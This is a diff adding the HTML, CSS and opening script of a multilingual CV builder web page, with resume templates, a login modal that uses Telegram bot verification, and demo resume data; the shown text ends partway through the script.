@@ -1,0 +1,1708 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="light">
+
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+    <title>CV Builder – Create Your Professional CV</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;600;800&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --bg: #f4f5f7;
+            --cd: #fff;
+            --tx: #111827;
+            --mu: #6b7280;
+            --ln: #e5e7eb;
+            --pr: #14285a;
+            --pt: #fff;
+            box-sizing: border-box;
+            padding-top: env(safe-area-inset-top, 0px);
+            padding-bottom: env(safe-area-inset-bottom, 0px);
+            color-scheme: light
+        }
+
+        :root[data-theme=dark] {
+            --bg: #0a0e17;
+            --cd: #121a2b;
+            --tx: #e8ecf4;
+            --mu: #93a0b8;
+            --ln: #24304a;
+            --pr: #3d5fd8;
+            color-scheme: dark
+        }
+
+        * {
+            box-sizing: border-box
+        }   
+
+        html {
+            scroll-padding-top: env(safe-area-inset-top, 0px)
+        }
+
+        body {
+            margin: 0;
+            background: var(--bg);
+            color: var(--tx);
+            font: 14px/1.5 Inter, system-ui, sans-serif;
+            transition: background .3s, color .3s
+        }
+
+        button,
+        input,
+        select,
+        textarea {
+            font: inherit;
+            color: inherit
+        }
+
+        header.top {
+            position: sticky;
+            top: 0;
+            z-index: 5;
+            display: flex;
+            gap: 10px;
+            align-items: center;
+            padding: 10px 20px;
+            background: var(--cd);
+            border-bottom: 1px solid var(--ln);
+            height: 58px
+        }
+
+        .logo {
+            font-weight: 800;
+            letter-spacing: -.02em;
+            font-size: 18px;
+            cursor: pointer;
+            margin-right: auto
+        }
+
+        .logo i {
+            font-style: normal;
+            background: var(--pr);
+            color: var(--pt);
+            border-radius: 6px;
+            padding: 1px 7px;
+            margin-right: 6px
+        }
+
+        .btn {
+            border: 1px solid var(--ln);
+            background: var(--cd);
+            border-radius: 10px;
+            padding: 8px 14px;
+            cursor: pointer;
+            transition: .2s
+        }
+
+        .btn:hover {
+            transform: translateY(-1px);
+            border-color: var(--pr)
+        }
+
+        .btn.p {
+            background: var(--pr);
+            color: var(--pt);
+            border-color: var(--pr)
+        }
+
+        .btn.s {
+            padding: 5px 10px;
+            font-size: 13px
+        }
+
+        select,
+        input,
+        textarea {
+            background: var(--bg);
+            border: 1px solid var(--ln);
+            border-radius: 8px;
+            padding: 7px 10px;
+            width: 100%
+        }
+
+        header select {
+            width: auto
+        }
+
+        #cvsel {
+            max-width: 150px
+        }
+
+        .me {
+            max-width: 760px;
+            margin: 0 auto;
+            padding: 36px 20px 0;
+            text-align: center;
+            animation: in .6s
+        }
+
+        .me h2 {
+            margin: 0 0 6px;
+            font-size: 22px
+        }
+
+        .me p {
+            margin: 0;
+            color: var(--mu)
+        }
+
+        .hero {
+            text-align: center;
+            padding: 72px 20px 36px;
+            animation: in .6s
+        }
+
+        .hero h1 {
+            font-size: clamp(32px, 6vw, 56px);
+            letter-spacing: -.03em;
+            margin: 0 0 14px
+        }
+
+        .hero p {
+            max-width: 620px;
+            margin: 0 auto 26px;
+            color: var(--mu);
+            font-size: 17px
+        }
+
+        .hero .btn {
+            padding: 12px 24px;
+            margin: 4px
+        }
+
+        @keyframes in {
+            from {
+                opacity: 0;
+                transform: translateY(12px)
+            }
+        }
+
+        .gal {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(290px, 1fr));
+            gap: 22px;
+            max-width: 1300px;
+            margin: 0 auto;
+            padding: 20px
+        }
+
+        .card.tc {
+            background: var(--cd);
+            border: 1px solid var(--ln);
+            border-radius: 14px;
+            padding: 12px;
+            cursor: pointer;
+            transition: .25s;
+            text-align: center
+        }
+
+        .card.tc:hover {
+            transform: translateY(-4px);
+            box-shadow: 0 14px 34px #0003
+        }
+
+        .th {
+            width: 270px;
+            height: 382px;
+            overflow: hidden;
+            margin: 0 auto 8px;
+            border: 1px solid var(--ln)
+        }
+
+        .th .cv {
+            zoom: .34;
+            pointer-events: none
+        }
+
+        #home {
+            display: block
+        }
+
+        #ed {
+            display: none;
+            grid-template-columns: minmax(340px, 450px) 1fr;
+            height: calc(100dvh - 58px - env(safe-area-inset-top, 0px) - env(safe-area-inset-bottom, 0px))
+        }
+
+        body.ed #home {
+            display: none
+        }
+
+        body.ed #ed {
+            display: grid
+        }
+
+        .formcol,
+        .pvcol {
+            display: flex;
+            flex-direction: column;
+            min-height: 0
+        }
+
+        .formcol {
+            border-right: 1px solid var(--ln);
+            background: var(--cd)
+        }
+
+        .fh {
+            padding: 12px;
+            display: grid;
+            gap: 8px;
+            border-bottom: 1px solid var(--ln)
+        }
+
+        .row {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 6px;
+            align-items: center
+        }
+
+        .bar {
+            height: 8px;
+            background: var(--ln);
+            border-radius: 9px;
+            overflow: hidden;
+            flex: 1
+        }
+
+        .bar i {
+            display: block;
+            height: 100%;
+            background: var(--pr);
+            width: 0;
+            transition: .4s
+        }
+
+        #form {
+            overflow: auto;
+            padding: 10px 12px 40px
+        }
+
+        details {
+            border: 1px solid var(--ln);
+            border-radius: 12px;
+            margin-bottom: 10px;
+            padding: 0 12px
+        }
+
+        summary {
+            cursor: pointer;
+            padding: 12px 0;
+            font-weight: 600
+        }
+
+        details[open] {
+            padding-bottom: 12px
+        }
+
+        label {
+            display: block;
+            font-size: 12px;
+            color: var(--mu);
+            margin-bottom: 8px
+        }
+
+        label input,
+        label textarea,
+        label select {
+            margin-top: 3px;
+            color: var(--tx)
+        }
+
+        .g {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 0 8px
+        }
+
+        .w {
+            grid-column: 1/-1
+        }
+
+        .card {
+            position: relative;
+            border: 1px dashed var(--ln);
+            border-radius: 10px;
+            padding: 10px;
+            margin-bottom: 8px
+        }
+
+        .x {
+            position: absolute;
+            right: 6px;
+            top: 6px;
+            border: 0;
+            background: none;
+            cursor: pointer;
+            color: var(--mu)
+        }
+
+        .sk {
+            display: flex;
+            gap: 6px;
+            margin-bottom: 6px
+        }
+
+        .sec {
+            display: flex;
+            gap: 8px;
+            align-items: center;
+            border: 1px solid var(--ln);
+            border-radius: 8px;
+            padding: 6px 10px;
+            margin-bottom: 6px;
+            cursor: grab;
+            background: var(--bg)
+        }
+
+        .sec span {
+            flex: 1
+        }
+
+        .sec input {
+            width: auto
+        }
+
+        .sec.over {
+            border-color: var(--pr)
+        }
+
+        .pvi {
+            width: 56px;
+            height: 56px;
+            border-radius: 50%;
+            object-fit: cover;
+            vertical-align: middle;
+            margin-right: 8px
+        }
+
+        .tb {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 8px;
+            align-items: center;
+            padding: 10px 14px;
+            border-bottom: 1px solid var(--ln);
+            background: var(--cd)
+        }
+
+        .tb select {
+            width: auto
+        }
+
+        .sw {
+            width: 22px;
+            height: 22px;
+            border-radius: 50%;
+            border: 2px solid var(--cd);
+            outline: 1px solid var(--ln);
+            cursor: pointer;
+            padding: 0
+        }
+
+        .tb input[type=color] {
+            width: 30px;
+            padding: 0;
+            height: 26px
+        }
+
+        #pvw {
+            overflow: auto;
+            flex: 1;
+            padding: 16px;
+            display: flex;
+            justify-content: center;
+            align-items: flex-start
+        }
+
+        #pv {
+            box-shadow: 0 10px 40px #0004
+        }
+
+        #pv .cv {
+            zoom: var(--z, 1)
+        }
+
+        .vm {
+            display: none;
+            position: fixed;
+            inset: 0;
+            background: #0008;
+            z-index: 20;
+            align-items: center;
+            justify-content: center;
+            padding: 16px
+        }
+
+        .vb2 {
+            background: var(--cd);
+            border-radius: 16px;
+            padding: 22px;
+            width: min(520px, 100%);
+            display: grid;
+            gap: 14px
+        }
+
+        #vmic.on {
+            background: #dc2626;
+            color: #fff;
+            animation: pl 1s infinite
+        }
+
+        @keyframes pl {
+            50% {
+                opacity: .5
+            }
+        }
+
+        .tabs {
+            display: none
+        }
+
+        #toast {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: var(--pr);
+            color: var(--pt);
+            padding: 10px 18px;
+            border-radius: 10px;
+            opacity: 0;
+            transition: .3s;
+            pointer-events: none;
+            z-index: 9
+        }
+
+        #toast.on {
+            opacity: 1
+        }
+
+        @media(max-width:900px) {
+            #ed {
+                grid-template-columns: 1fr
+            }
+
+            .pvcol {
+                display: none
+            }
+
+            body.pv .formcol {
+                display: none
+            }
+
+            body.pv .pvcol {
+                display: flex
+            }
+
+            .tabs {
+                display: flex;
+                gap: 6px
+            }
+
+            header.top {
+                padding: 8px 10px;
+                gap: 6px
+            }
+
+            .logo span {
+                display: none
+            }
+        }
+
+        #printroot {
+            display: none
+        }
+
+        @media print {
+            @page {
+                size: A4;
+                margin: 0
+            }
+
+            #app {
+                display: none !important
+            }
+
+            #printroot {
+                display: block
+            }
+
+            html,
+            body {
+                background: #fff
+            }
+
+            .cv {
+                zoom: 1 !important;
+                -webkit-print-color-adjust: exact;
+                print-color-adjust: exact
+            }
+        }
+
+        .ft {
+            margin-top: 40px;
+            background: var(--cd);
+            border-top: 1px solid var(--ln);
+            padding: 28px 20px 40px
+        }
+
+        .ft>* {
+            max-width: 760px;
+            margin-left: auto;
+            margin-right: auto
+        }
+
+        .fi {
+            display: flex;
+            flex-wrap: wrap;
+            gap: 6px 16px;
+            align-items: center
+        }
+
+        .fi a {
+            color: var(--pr)
+        }
+
+        :root[data-theme=dark] .fi a {
+            color: #9db4ff
+        }
+
+        .cf {
+            display: grid;
+            gap: 8px;
+            margin-bottom: 12px
+        }
+
+        .cn {
+            color: var(--mu);
+            font-size: 13px
+        }
+
+        .cm {
+            border: 1px solid var(--ln);
+            border-radius: 10px;
+            padding: 10px 12px;
+            margin-bottom: 8px;
+            background: var(--bg);
+            white-space: pre-wrap;
+            word-break: break-word
+        }
+
+        .cm small {
+            color: var(--mu);
+            display: block;
+            margin-bottom: 2px
+        }
+
+        .cm .x {
+            position: static;
+            float: right
+        }
+
+        /* CV templates */
+        .cv {
+            width: 794px;
+            min-height: 1123px;
+            background: #fff;
+            color: #1f2937;
+            font: 13px/1.5 var(--ff, var(--dff, Inter, system-ui, sans-serif));
+            box-sizing: border-box
+        }
+
+        .cv * {
+            box-sizing: border-box
+        }
+
+        .cv h1 {
+            margin: 0;
+            font-size: 36px;
+            line-height: 1.1;
+            font-weight: 400
+        }
+
+        .cv h1 b {
+            font-weight: 800
+        }
+
+        .cv .tt {
+            font-size: 15px;
+            color: var(--ac);
+            margin: 4px 0 10px
+        }
+
+        .cv h3 {
+            margin: 20px 0 8px;
+            font-size: 11.5px;
+            letter-spacing: .16em;
+            text-transform: uppercase;
+            color: var(--ac)
+        }
+
+        .cv p {
+            margin: 3px 0 6px;
+            white-space: pre-line
+        }
+
+        .cv .r {
+            display: flex;
+            justify-content: space-between;
+            gap: 10px
+        }
+
+        .cv .sub {
+            color: #6b7280
+        }
+
+        .cv .it {
+            margin-bottom: 10px
+        }
+
+        .cv .ct {
+            font-size: 12px;
+            color: #4b5563
+        }
+
+        .cv .ph {
+            width: 112px;
+            height: 112px;
+            border-radius: 50%;
+            object-fit: cover
+        }
+
+        .cv .chips {
+            list-style: none;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            flex-wrap: wrap;
+            gap: 6px
+        }
+
+        .cv .chips li {
+            background: color-mix(in srgb, var(--ac) 12%, #fff);
+            border-radius: 99px;
+            padding: 2px 10px;
+            font-size: 12px
+        }
+
+        .cv .hd {
+            display: flex;
+            justify-content: space-between;
+            align-items: center
+        }
+
+        .cv.side {
+            display: grid;
+            grid-template-columns: 250px 1fr
+        }
+
+        .cv aside {
+            padding: 40px 26px
+        }
+
+        .cv aside .ct {
+            margin: 12px 0
+        }
+
+        .cv main {
+            padding: 44px 40px
+        }
+
+        .cv .ph.nm {
+            color: #999
+        }
+
+        .t1 .hd {
+            margin: 48px 52px 0;
+            padding-bottom: 20px;
+            border-bottom: 2px solid var(--ac)
+        }
+
+        .t1 h1 {
+            font-weight: 300
+        }
+
+        .t1 .body {
+            padding: 0 52px 48px
+        }
+
+        .t2 aside {
+            background: color-mix(in srgb, var(--ac) 30%, #0b0f1a);
+            color: #e5e7eb
+        }
+
+        .t2 aside h3 {
+            color: #fff;
+            border-bottom: 1px solid #fff4;
+            padding-bottom: 4px
+        }
+
+        .t2 aside .ct,
+        .t2 aside .sub {
+            color: #c7d0e0
+        }
+
+        .t2 aside .chips li {
+            background: #ffffff22;
+            color: #fff
+        }
+
+        .t2 .ph {
+            margin-bottom: 10px
+        }
+
+        .t3 {
+            --dff: Georgia, serif
+        }
+
+        .t3 .hd {
+            flex-direction: column-reverse;
+            text-align: center;
+            gap: 10px;
+            margin: 44px 52px 0;
+            padding-bottom: 14px;
+            border-bottom: 1px solid #222
+        }
+
+        .t3 .tt {
+            color: #444;
+            font-style: italic
+        }
+
+        .t3 h3 {
+            color: #111;
+            border-bottom: 1px solid #bbb;
+            padding-bottom: 3px;
+            letter-spacing: .1em
+        }
+
+        .t3 .body {
+            padding: 0 52px 48px
+        }
+
+        .t4 {
+            --dff: Georgia, serif
+        }
+
+        .t4.side {
+            grid-template-columns: 1fr 250px
+        }
+
+        .t4 aside {
+            order: 2;
+            background: #eceef1
+        }
+
+        .t4 aside h3 {
+            color: #374151
+        }
+
+        .t4 h1 {
+            font-weight: 300
+        }
+
+        .t4 .chips li {
+            background: #fff
+        }
+
+        .t5 .hd {
+            background: var(--ac);
+            color: #fff;
+            padding: 40px 52px
+        }
+
+        .t5 .tt,
+        .t5 .ct {
+            color: #dbe4ff
+        }
+
+        .t5 .body {
+            padding: 10px 52px 48px
+        }
+
+        .t5 h3 {
+            border-left: 4px solid var(--ac);
+            padding-left: 10px;
+            color: #111
+        }
+
+        .t6 .hd {
+            flex-direction: column;
+            text-align: center;
+            padding: 56px 52px 8px
+        }
+
+        .t6 h1 {
+            font-size: 46px;
+            font-weight: 200;
+            letter-spacing: .12em;
+            text-transform: uppercase
+        }
+
+        .t6 .tt {
+            letter-spacing: .3em;
+            text-transform: uppercase;
+            font-size: 12px;
+            color: #6b7280
+        }
+
+        .t6 .ph {
+            border-radius: 4px;
+            margin-top: 14px
+        }
+
+        .t6 .body {
+            padding: 0 64px 56px
+        }
+
+        .t6 h3 {
+            color: #111;
+            text-align: center;
+            font-weight: 600
+        }
+
+        .t6 .chips li {
+            background: none;
+            border: 1px solid #d1d5db
+        }
+
+        .t7 {
+            border-top: 12px solid var(--ac)
+        }
+
+        .t7 aside {
+            background: color-mix(in srgb, var(--ac) 9%, #fff)
+        }
+
+        .t7 .ph {
+            border-radius: 8px;
+            width: 100%;
+            height: 190px
+        }
+
+        .t8 {
+            --dff: Georgia, serif
+        }
+
+        .t8 .hd {
+            background: #0f0f10;
+            color: #fff;
+            padding: 44px 52px;
+            border-bottom: 6px solid var(--ac)
+        }
+
+        .t8 .tt {
+            color: #e5e7eb;
+            text-transform: uppercase;
+            letter-spacing: .15em;
+            font-size: 12px
+        }
+
+        .t8 .ct {
+            color: #d1d5db
+        }
+
+        .t8 .ph {
+            border-radius: 4px
+        }
+
+        .t8 .body {
+            padding: 8px 52px 48px
+        }
+
+        .t8 h3 {
+            color: #0f0f10;
+            border-bottom: 2px solid #0f0f10;
+            padding-bottom: 4px
+        }
+
+        /* Auth Modal & Header Styles */
+        .auth-tabs {
+            display: flex;
+            gap: 8px;
+            margin-bottom: 12px;
+            border-bottom: 1px solid var(--ln);
+            padding-bottom: 8px;
+        }
+
+        .auth-tab {
+            flex: 1;
+            padding: 8px;
+            border-radius: 8px;
+            border: 1px solid transparent;
+            background: none;
+            cursor: pointer;
+            font-weight: 600;
+            color: var(--mu);
+            transition: .2s;
+        }
+
+        .auth-tab.active {
+            background: var(--pr);
+            color: var(--pt);
+        }
+
+        .auth-field {
+            display: flex;
+            flex-direction: column;
+            gap: 4px;
+            margin-bottom: 8px;
+            text-align: left;
+        }
+
+        .auth-field label {
+            font-size: 12px;
+            color: var(--mu);
+            margin: 0;
+        }
+
+        .pass-wrap {
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+
+        .pass-wrap input {
+            padding-right: 36px;
+        }
+
+        .pass-toggle {
+            position: absolute;
+            right: 8px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: 0;
+            cursor: pointer;
+            color: var(--mu);
+            font-size: 15px;
+            padding: 4px;
+            line-height: 1;
+        }
+
+        #authErr {
+            color: #dc2626;
+            font-size: 12px;
+            margin-bottom: 6px;
+            display: none;
+        }
+
+        .user-badge {
+            display: flex;
+            align-items: center;
+            gap: 6px;
+            padding: 4px 10px;
+            border-radius: 16px;
+            background: var(--bg);
+            border: 1px solid var(--ln);
+            font-size: 12px;
+            font-weight: 600;
+        }
+    </style>
+</head>
+
+<body>
+    <div id="app">
+        <header class="top">
+            <div class="logo" id="logo"><i>CV</i><span>Builder</span></div>
+            <div class="tabs"><button class="btn s" id="tE">✎</button><button class="btn s" id="tP">👁</button></div>
+            <select id="cvsel" style="display:none"></select>
+            <select id="lang">
+                <option value="en">EN</option>
+                <option value="uz">UZ</option>
+                <option value="ru">RU</option>
+            </select>
+            <button class="btn s" id="theme">◐</button>
+            <div id="authHeader" style="display:flex;align-items:center;gap:6px;">
+                <a href="https://t.me/cvresumecodebot" target="_blank" rel="noopener" class="btn s" id="tgBotHeaderLink"
+                    style="display:inline-flex;align-items:center;gap:5px;text-decoration:none;background:#229ED9;color:#fff;border-color:#229ED9;font-weight:600;"
+                    title="Telegram Bot (@cvresumecodebot)">
+                    <svg width="14" height="14" viewBox="0 0 24 24" fill="currentColor">
+                        <path
+                            d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm4.64 6.8c-.15 1.58-.8 5.42-1.13 7.19-.14.75-.42 1-.68 1.03-.58.05-1.02-.38-1.58-.75-.88-.58-1.38-.94-2.23-1.5-.99-.65-.35-1.01.22-1.59.15-.15 2.71-2.48 2.76-2.69a.2.2 0 00-.05-.18c-.06-.05-.14-.03-.21-.02-.09.02-1.49.95-4.22 2.79-.4.27-.76.41-1.08.4-.36-.01-1.04-.2-1.55-.37-.63-.2-1.12-.31-1.08-.66.02-.18.27-.36.74-.55 2.92-1.27 4.86-2.11 5.83-2.51 2.78-1.16 3.35-1.36 3.73-1.36.08 0 .27.02.39.12.1.08.13.19.14.27-.01.06.01.24 0 .38z" />
+                    </svg>
+                    <span>Telegram Bot</span>
+                </a>
+                <button class="btn s p" id="openAuthBtn">Kirish</button>
+                <div id="userProfile" style="display:none;align-items:center;gap:6px;">
+                    <div class="user-badge" id="userBadge">👤 <span id="uName"></span></div>
+                    <button class="btn s" id="logoutBtn" title="Chiqish">🚪</button>
+                </div>
+            </div>
+        </header>
+        <main id="home">
+            <section class="me">
+                <h2 id="mh"></h2>
+                <p id="mp"></p>
+            </section>
+            <section class="hero">
+                <h1 data-t="heroT"></h1>
+                <p data-t="heroS"></p><button class="btn p" id="h1b" data-t="create"></button><button class="btn"
+                    id="h2b" data-t="choose"></button><button class="btn p" id="h3b"></button>
+            </section>
+            <div class="gal" id="gal"></div>
+            <footer class="ft">
+                <div class="fi"><b id="fco">CV Builder</b><span id="fme"></span><a
+                        href="https://t.me/A_B_U_B_A_K_R_X_O_N" target="_blank" rel="noopener">✈
+                        @A_B_U_B_A_K_R_X_O_N</a></div>
+                <h3 id="fh"></h3>
+                <div id="cf" class="cf"><input id="cname" maxlength="40"><textarea id="ctext" rows="3"
+                        maxlength="500"></textarea><button class="btn p" id="csend"></button></div>
+                <div id="cn" class="cn"></div>
+                <div id="cl2"></div>
+            </footer>
+        </main>
+        <div id="ed">
+            <div class="formcol">
+                <div class="fh">
+                    <div class="row"><input id="nm" data-t="cvname" placeholder="CV"><button class="btn s"
+                            id="dup"></button><button class="btn s" id="rst"></button><button class="btn s p"
+                            id="vb">🎤</button></div>
+                    <div class="row"><span id="cl" style="font-size:12px;color:var(--mu)"></span>
+                        <div class="bar"><i id="bi"></i></div><b id="pc"></b>
+                    </div>
+                </div>
+                <div id="form"></div>
+            </div>
+            <div class="pvcol">
+                <div class="tb"><select id="tpl"></select><span id="sws" class="row"></span><input type="color"
+                        id="col"><select id="fnt"></select>
+                    <span class="row" style="margin-left:auto"><button class="btn s" id="bE"></button><button
+                            class="btn s" id="bS"></button><button class="btn s" id="bPr"></button><button
+                            class="btn s p" id="bPdf"></button></span>
+                </div>
+                <div id="pvw">
+                    <div id="pv"></div>
+                </div>
+            </div>
+        </div>
+    </div>
+    <div id="vm" class="vm">
+        <div class="vb2">
+            <div class="bar"><i id="vp"></i></div>
+            <h2 id="vq" style="margin:0"></h2>
+            <div class="row"><input id="vin"><button class="btn" id="vmic">🎤</button></div>
+            <div class="row"><button class="btn p" id="vnx"></button><button class="btn" id="vsk"></button><button
+                    class="btn" id="vcl" style="margin-left:auto"></button></div>
+            <div id="vnote" class="cn"></div>
+        </div>
+    </div>
+    <div id="authModal" class="vm">
+        <div class="vb2" style="max-width:390px;position:relative;">
+            <button class="x" id="authClose" style="top:12px;right:12px;font-size:18px;">✕</button>
+
+            <!-- Step 1: Login / Register -->
+            <div id="authStep1">
+                <div class="auth-tabs">
+                    <button class="auth-tab active" id="tabLogin">Kirish</button>
+                    <button class="auth-tab" id="tabRegister">Ro‘yxatdan o‘tish</button>
+                </div>
+                <div id="authErr"
+                    style="display:none;color:#dc2626;font-size:12px;margin-bottom:8px;padding:6px 10px;background:#fee2e2;border-radius:6px;">
+                </div>
+                <form id="authForm" onsubmit="return false;" style="display:grid;gap:8px;">
+                    <div class="auth-field" id="fgName" style="display:none;">
+                        <label id="lblAuthName">Ism va familiya</label>
+                        <input type="text" id="authName" placeholder="Abubakr Mahmudov">
+                    </div>
+                    <div class="auth-field">
+                        <label id="lblAuthContact">Telefon yoki Email</label>
+                        <input type="text" id="authContact" placeholder="+998 90 123 45 67 / user@mail.com" required>
+                    </div>
+                    <div class="auth-field">
+                        <label id="lblAuthPass">Parol</label>
+                        <div class="pass-wrap">
+                            <input type="password" id="authPassword" placeholder="••••••••" required>
+                            <button type="button" class="pass-toggle" id="passToggle">👁</button>
+                        </div>
+                    </div>
+                    <button class="btn p" id="authSubmit"
+                        style="margin-top:8px;padding:10px;font-weight:600;">Kodni olish</button>
+                    <div style="text-align:center;margin-top:8px;font-size:12px;color:var(--mu);">
+                        🤖 Telegram bot: <a href="https://t.me/cvresumecodebot" target="_blank" rel="noopener"
+                            style="color:#229ED9;font-weight:600;text-decoration:none;">@cvresumecodebot</a>
+                    </div>
+                </form>
+            </div>
+
+            <!-- Step 2: Verification Code -->
+            <div id="authStep2" style="display:none;text-align:center;">
+                <div style="font-size:32px;margin-bottom:4px;">🔐</div>
+                <h3 id="lblVerifyTitle" style="margin:0 0 6px;">Tasdiqlash kodi</h3>
+                <p id="lblVerifySub" style="color:var(--mu);font-size:13px;margin:0 0 16px;">
+                    Tasdiqlash kodi Telegram botingizga yuborildi: <a href="https://t.me/cvresumecodebot"
+                        target="_blank" rel="noopener"
+                        style="color:#229ED9;font-weight:600;text-decoration:underline;">@cvresumecodebot</a>. Kodni
+                    kiriting:
+                </p>
+
+                <div id="authCodeErr"
+                    style="display:none;color:#dc2626;font-size:12px;margin-bottom:10px;padding:6px 10px;background:#fee2e2;border-radius:6px;">
+                </div>
+
+                <div style="margin-bottom:14px;">
+                    <input type="text" id="verifyCodeInput" maxlength="6" placeholder="000000"
+                        style="text-align:center;font-size:24px;font-weight:700;letter-spacing:8px;padding:10px;width:200px;margin:0 auto;display:block;">
+                </div>
+
+                <div style="display:grid;gap:8px;">
+                    <button class="btn p" id="btnVerifyCode"
+                        style="padding:10px;font-weight:600;font-size:14px;">Tekshirish va Kirish</button>
+                    <div
+                        style="display:flex;justify-content:space-between;align-items:center;margin-top:4px;font-size:12px;">
+                        <button type="button" id="btnBackToStep1"
+                            style="background:none;border:none;color:var(--mu);cursor:pointer;padding:4px;">←
+                            Ortga</button>
+                        <button type="button" id="btnResendCode"
+                            style="background:none;border:none;color:var(--pr);cursor:pointer;padding:4px;font-weight:600;">Kodni
+                            qayta yuborish</button>
+                    </div>
+                </div>
+            </div>
+
+        </div>
+    </div>
+    <div id="printroot"></div>
+    <div id="toast"></div>
+    <script>
+        const $ = s => document.querySelector(s), esc = s => String(s ?? "").replace(/[&<>"]/g, c => ({ "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;" }[c]));
+        const K = "create,choose,heroT,heroS,tpls,personal,fn,ln,ttl,about,phone,email,addr,photo,exp,job,company,loc,start,end,desc,edu,school,degree,field,sy,gy,skills,addSkill,langs,language,lv,l0,l1,l2,l3,l4,certs,certName,org,date,add,del,secs,tpl,accent,font,fdef,pdf,print,save,edit,reset,dup,compl,saved,sure,cvname,prev,home,hint".split(",");
+        const R = {
+            en: "Create CV|Choose Template|Create Your Professional CV|Create a professional resume in minutes. Enter your information, choose a template, and download your CV.|Templates|Personal Information|First name|Last name|Professional title|About me|Phone|Email|Address|Profile photo|Work Experience|Job title|Company|Location|Start date|End date|Job description|Education|School / University|Degree|Field of study|Start year|Graduation year|Skills|Add a skill, press Enter|Languages|Language|Proficiency|Native|Fluent|Advanced|Intermediate|Basic|Certificates|Certificate name|Organization|Date|Add|Delete|Sections (drag to reorder, tick to show)|Template|Accent|Font|Template default|Download PDF|Print CV|Save CV|Edit CV|Reset|Duplicate|Completion|Saved|Reset this CV?|CV name|Preview|Home|In the print dialog choose “Save as PDF”",
+            uz: "CV yaratish|Shablon tanlash|Professional CV yarating|Bir necha daqiqada professional rezyume yarating. Ma’lumotlaringizni kiriting, shablonni tanlang va CV’ni yuklab oling.|Shablonlar|Shaxsiy ma’lumotlar|Ism|Familiya|Kasbiy lavozim|Men haqimda|Telefon|Email|Manzil|Profil rasmi|Ish tajribasi|Lavozim|Kompaniya|Joylashuv|Boshlanish sanasi|Tugash sanasi|Ish tavsifi|Ta’lim|Maktab / universitet|Daraja|Yo‘nalish|Boshlanish yili|Bitirish yili|Ko‘nikmalar|Ko‘nikma qo‘shing, Enter bosing|Tillar|Til|Darajasi|Ona tili|Erkin|Yuqori|O‘rta|Boshlang‘ich|Sertifikatlar|Sertifikat nomi|Tashkilot|Sana|Qo‘shish|O‘chirish|Bo‘limlar (tartib uchun suring, belgilang)|Shablon|Rang|Shrift|Shablon standarti|PDF yuklab olish|Chop etish|CV saqlash|CV tahrirlash|Tozalash|Nusxa olish|To‘ldirilgan|Saqlandi|CV tozalansinmi?|CV nomi|Ko‘rinish|Bosh sahifa|Oynada “PDF sifatida saqlash”ni tanlang",
+            ru: "Создать резюме|Выбрать шаблон|Создайте профессиональное резюме|Создайте резюме за несколько минут. Введите данные, выберите шаблон и скачайте резюме.|Шаблоны|Личная информация|Имя|Фамилия|Должность|О себе|Телефон|Email|Адрес|Фото профиля|Опыт работы|Должность|Компания|Город|Дата начала|Дата окончания|Описание работы|Образование|Школа / университет|Степень|Специальность|Год начала|Год окончания|Навыки|Добавьте навык, нажмите Enter|Языки|Язык|Уровень|Родной|Свободно|Продвинутый|Средний|Базовый|Сертификаты|Название сертификата|Организация|Дата|Добавить|Удалить|Разделы (перетащите, отметьте)|Шаблон|Цвет|Шрифт|По умолчанию|Скачать PDF|Печать|Сохранить|Редактировать|Сбросить|Дублировать|Заполнено|Сохранено|Сбросить резюме?|Название|Просмотр|Главная|В окне печати выберите «Сохранить как PDF»"
+        };
+        const T = {}; for (const l in R) { T[l] = {}; R[l].split("|").forEach((v, i) => T[l][K[i]] = v) }
+        const TN = ["Modern Minimal", "Dark Sidebar", "Classic Professional", "Elegant Grey", "Corporate Blue", "Clean White", "Two-Column Resume", "Executive Resume"];
+        const FONTS = { sans: "Inter,system-ui,sans-serif", serif: "Georgia,serif", round: "'Trebuchet MS',sans-serif", mono: "'Courier New',monospace" };
+        const ACC = ["#1e3a8a", "#111827", "#374151", "#0f766e", "#7c2d12", "#6d28d9"];
+        const ORD = ["about", "experience", "education", "skills", "languages", "certs"], TK = { about: "about", experience: "exp", education: "edu", skills: "skills", languages: "langs", certs: "certs" };
+        const BL = { experience: { job: "", company: "", loc: "", start: "", end: "", desc: "" }, education: { school: "", degree: "", field: "", sy: "", gy: "" }, certs: { certName: "", org: "", date: "" }, languages: { n: "", lv: "2" } };
+        const FL = { experience: ["job", "company", "loc", "start", "end", "desc"], education: ["school", "degree", "field", "sy", "gy"], certs: ["certName", "org", "date"] };
+        const SEC = { experience: "exp", education: "edu", skills: "skills", languages: "langs", certs: "certs" };
+        const def = () => ({ name: "My CV", tpl: 1, ac: "#1e3a8a", font: "default", order: [...ORD], hidden: [], d: { fn: "", ln: "", ttl: "", about: "", phone: "", email: "", addr: "", photo: "", experience: [], education: [], skills: [], languages: [], certs: [] } });
+        const DEMO = { ...def(), d: { fn: "Alex", ln: "Morgan", ttl: "Product Designer", about: "Creative and detail-oriented professional with 6+ years of experience delivering clear, user-centred solutions.", phone: "+998 90 123 45 67", email: "alex@example.com", addr: "Tashkent, Uzbekistan", photo: "", experience: [{ job: "Senior Designer", company: "Northwind", loc: "Tashkent", start: "2021", end: "Present", desc: "Led a team of 4 designers.\nImproved conversion by 28%." }, { job: "Designer", company: "Studio Nine", loc: "Samarkand", start: "2018", end: "2021", desc: "Built design systems and brand identities." }], education: [{ school: "Westminster University", degree: "BA", field: "Design", sy: "2014", gy: "2018" }], skills: ["Figma", "UX Research", "Branding", "Prototyping", "Teamwork"], languages: [{ n: "English", lv: "1" }, { n: "Uzbek", lv: "0" }, { n: "Russian", lv: "2" }], certs: [{ certName: "Google UX Design", org: "Coursera", date: "2022" }] } };
